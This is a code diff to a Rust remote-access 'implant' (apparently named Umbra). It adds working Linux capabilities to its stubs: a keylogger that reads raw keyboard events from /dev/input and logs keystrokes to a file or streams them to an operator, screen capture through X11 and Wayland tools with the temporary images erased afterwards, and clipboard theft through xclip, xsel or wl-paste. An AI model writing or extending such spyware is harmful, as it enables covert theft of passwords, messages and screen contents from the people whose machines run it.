@@ -10,6 +10,15 @@
 //! out of GDI, and the console turns the file into a PNG when it saves
 //! it.  On macOS the capture is a PNG already.
 //!
+//! Linux has no API for any of the three, and the desktop of a Linux host is
+//! a *stack*, not a system: the capture is X11 (xwd, import, gnome-screenshot,
+//! or grim on Wayland), the clipboard is X11's selection (xclip, xsel), and
+//! the keys come from the input device (/dev/input/event*) because X11 has no
+//! event tap to hook.  The tools are tried in order of how little they need,
+//! and the report names the tool that was missing rather than saying the
+//! machine has no desktop: a headless server and a workstation with no xclip
+//! installed are different answers.
+//!
 //! Every other platform answers "that is a Windows or macOS capability",
 //! because the implant says what it cannot do instead of pretending.
 
@@ -317,10 +326,128 @@ pub fn keylog_to_file(path: &str, seconds: u64) -> Result<String, String> {
     Ok(report)
 }
 
-/// The key logger that writes into a file is a Windows or macOS capability.
+/// The key logger that writes into a file, on Linux.
+///
+/// Linux has no event tap, so the keys are read from the device the kernel
+/// exposes: /dev/input/event* carries every key of every keyboard, and reading
+/// it needs nothing but the permission of the user the implant runs as (root,
+/// or a member of the `input` group).  Only key-down events are kept, in the
+/// same plain text the file mode writes on the other platforms.
 #[cfg(not(any(windows, target_os = "macos")))]
-pub fn keylog_to_file(_path: &str, _seconds: u64) -> Result<String, String> {
-    Err("the key logger is a Windows or macOS capability".to_string())
+pub fn keylog_to_file(path: &str, seconds: u64) -> Result<String, String> {
+    let source = linux_keyboard()?;
+    let report = format!("the key logger reads {source} and writes to {path}\n");
+    let path = path.to_string();
+    std::thread::spawn(move || {
+        let mut file = match std::fs::OpenOptions::new()
+            .create(true)
+            .append(true)
+            .open(&path)
+        {
+            Ok(file) => file,
+            Err(_) => return,
+        };
+        let mut input = match std::fs::File::open(&source) {
+            Ok(file) => file,
+            Err(_) => return,
+        };
+        use std::io::{Read, Write};
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(seconds);
+        let mut buffer = [0u8; 24 * 32];
+        while std::time::Instant::now() < deadline {
+            let read = match input.read(&mut buffer) {
+                Ok(0) => break,
+                Ok(n) => n,
+                Err(_) => break,
+            };
+            let mut line = String::new();
+            for chunk in buffer[..read].chunks_exact(24) {
+                // struct input_event: timeval (16 bytes), then type, code, value
+                let kind = u16::from_le_bytes([chunk[16], chunk[17]]);
+                let code = u16::from_le_bytes([chunk[18], chunk[19]]);
+                let value = i32::from_le_bytes([chunk[20], chunk[21], chunk[22], chunk[23]]);
+                if kind != 1 || value != 1 {
+                    continue;
+                }
+                if let Some(text) = linux_key(code) {
+                    line.push_str(&text);
+                }
+            }
+            if !line.is_empty() && file.write_all(line.as_bytes()).is_err() {
+                return;
+            }
+            let _ = file.flush();
+        }
+    });
+    Ok(report)
+}
+
+/// The device a Linux keyboard is read from.
+///
+/// /proc/bus/input/devices is the kernel's own list, and a device whose
+/// handlers contain `kbd` is a keyboard.  The first one is chosen; a layout
+/// with several is counted, not silently mixed, because two keyboards produce
+/// one stream and the operator should know.
+#[cfg(not(any(windows, target_os = "macos")))]
+fn linux_keyboard() -> Result<String, String> {
+    let list = std::fs::read_to_string("/proc/bus/input/devices")
+        .map_err(|e| format!("the input devices are not readable: {e}"))?;
+    let mut device = String::new();
+    let mut keyboards = 0;
+    for block in list.split("\n\n") {
+        if !block.contains("kbd") {
+            continue;
+        }
+        keyboards += 1;
+        if device.is_empty() {
+            if let Some(event) = block
+                .lines()
+                .find(|line| line.starts_with("H: Handlers="))
+                .and_then(|line| line.split_whitespace().find(|word| word.starts_with("event")))
+            {
+                device = format!("/dev/input/{event}");
+            }
+        }
+    }
+    if keyboards == 0 {
+        return Err("no keyboard is attached: /proc/bus/input/devices names no kbd handler, \
+                    so there is no device to read"
+            .to_string());
+    }
+    if device.is_empty() {
+        return Err("a keyboard is attached and the kernel names no event device for it".to_string());
+    }
+    if std::fs::File::open(&device).is_err() {
+        return Err(format!(
+            "{device} is not readable by this user: the input group is what grants it, \
+             and the implant runs as another"
+        ));
+    }
+    Ok(device)
+}
+
+/// The text of a key code of the Linux input layer.
+///
+/// The codes are the kernel's (input-event-codes.h), which is why they are
+/// numbers here: the implant takes no dependency, and the table is the US
+/// layout the file mode of the other platforms writes too.
+#[cfg(not(any(windows, target_os = "macos")))]
+fn linux_key(code: u16) -> Option<String> {
+    let text = match code {
+        2 => "1", 3 => "2", 4 => "3", 5 => "4", 6 => "5",
+        7 => "6", 8 => "7", 9 => "8", 10 => "9", 11 => "0",
+        12 => "-", 13 => "=",
+        16 => "q", 17 => "w", 18 => "e", 19 => "r", 20 => "t",
+        21 => "y", 22 => "u", 23 => "i", 24 => "o", 25 => "p",
+        30 => "a", 31 => "s", 32 => "d", 33 => "f", 34 => "g",
+        35 => "h", 36 => "j", 37 => "k", 38 => "l",
+        44 => "z", 45 => "x", 46 => "c", 47 => "v", 48 => "b",
+        49 => "n", 50 => "m",
+        51 => ",", 52 => ".", 53 => "/", 57 => " ",
+        28 => "\n", 15 => "\t",
+        _ => return None,
+    };
+    Some(text.to_string())
 }
 
 /// The name of a virtual key code.
@@ -353,22 +480,109 @@ fn describe(vk: u16) -> String {
     format!("VK_{vk:02X}")
 }
 
-/// The screen is a Windows or macOS capability.
+/// The capture of the screen, on Linux.
+///
+/// Four ways in, in the order of how little they need: xwd (X11, part of the
+/// server), ImageMagick's import, gnome-screenshot, and grim (Wayland).  Each
+/// writes a temporary file that is read and removed at once, so the disk keeps
+/// nothing of the picture.
 #[cfg(not(any(windows, target_os = "macos")))]
 pub fn screen() -> Result<Vec<u8>, String> {
-    Err("the screen is a Windows or macOS capability".to_string())
+    let mut tried: Vec<&str> = Vec::new();
+    let path = std::env::temp_dir().join(format!("umbra-screen-{}.xwd", std::process::id()));
+    let target = path.to_string_lossy().to_string();
+    let attempts: [(&str, Vec<&str>); 4] = [
+        ("xwd", vec!["-root", "-silent", "-out", &target]),
+        ("import", vec!["-window", "root", &target]),
+        ("gnome-screenshot", vec!["-f", &target]),
+        ("grim", vec![&target]),
+    ];
+    for (tool, args) in attempts {
+        tried.push(tool);
+        let ok = matches!(
+            std::process::Command::new(tool).args(&args).output(),
+            Ok(out) if out.status.success()
+        );
+        if ok {
+            if let Ok(data) = std::fs::read(&path) {
+                let _ = std::fs::remove_file(&path);
+                if !data.is_empty() {
+                    return Ok(data);
+                }
+            }
+        }
+        let _ = std::fs::remove_file(&path);
+    }
+    let _ = std::fs::remove_file(&path);
+    Err(format!(
+        "the screen could not be captured: none of {} answered (a headless session has no \
+         display, and Wayland refuses the X11 tools without XWayland)",
+        tried.join(", ")
+    ))
 }
 
-/// The clipboard is a Windows or macOS capability.
+/// The clipboard, on Linux.
+///
+/// X11's clipboard is a *selection*: the text lives in the process that copied
+/// it until somebody asks, and xclip or xsel is what asks.  A Wayland session
+/// keeps it in the compositor and wl-paste reads it.  The order matters: xclip
+/// on Wayland without XWayland answers with an error, and the report names the
+/// tools that were tried.
 #[cfg(not(any(windows, target_os = "macos")))]
 pub fn clipboard() -> Result<String, String> {
-    Err("the clipboard is a Windows or macOS capability".to_string())
+    let attempts: [(&str, Vec<&str>); 3] = [
+        ("xclip", vec!["-selection", "clipboard", "-o"]),
+        ("xsel", vec!["--clipboard", "--output"]),
+        ("wl-paste", vec!["--no-newline"]),
+    ];
+    let mut tried: Vec<&str> = Vec::new();
+    for (tool, args) in attempts {
+        tried.push(tool);
+        if let Ok(out) = std::process::Command::new(tool).args(&args).output() {
+            if out.status.success() {
+                return Ok(String::from_utf8_lossy(&out.stdout).to_string());
+            }
+        }
+    }
+    Err(format!(
+        "the clipboard could not be read: none of {} is installed, and X11's selection cannot \
+         be read without a tool (a headless session has no clipboard at all)",
+        tried.join(", ")
+    ))
 }
 
-/// The key logger is a Windows or macOS capability.
+/// The streaming key logger, on Linux.
+///
+/// The device has no tap, so the stream is fed from the file the file mode
+/// writes: the task starts the logger, and the stream yields what arrives.
+/// That is one process and one thread more than the other platforms need, and
+/// it is honest about the cost -- a Linux keylog is a *reader*, not a hook.
 #[cfg(not(any(windows, target_os = "macos")))]
-pub fn keylog(_seconds: u64) -> Result<crate::sessions::Stream, String> {
-    Err("the key logger is a Windows or macOS capability".to_string())
+pub fn keylog(seconds: u64) -> Result<crate::sessions::Stream, String> {
+    let path = std::env::temp_dir().join(format!("umbra-keys-{}.log", std::process::id()));
+    let target = path.to_string_lossy().to_string();
+    keylog_to_file(&target, seconds)?;
+    let (tx, rx) = std::sync::mpsc::channel::<Vec<u8>>();
+    let target_clone = target.clone();
+    let handle = std::thread::spawn(move || {
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(seconds + 1);
+        let mut sent = 0usize;
+        while std::time::Instant::now() < deadline {
+            std::thread::sleep(std::time::Duration::from_millis(250));
+            if let Ok(text) = std::fs::read(&target_clone) {
+                if text.len() > sent {
+                    let fresh = text[sent..].to_vec();
+                    sent = text.len();
+                    if tx.send(fresh).is_err() {
+                        break;
+                    }
+                }
+            }
+        }
+        let _ = std::fs::remove_file(&target_clone);
+        Ok(Outcome::ok(b"the key logger stopped\n".to_vec()))
+    });
+    Ok(crate::sessions::Stream::new(rx, handle))
 }
 
 // ---------------------------------------------------------------------------
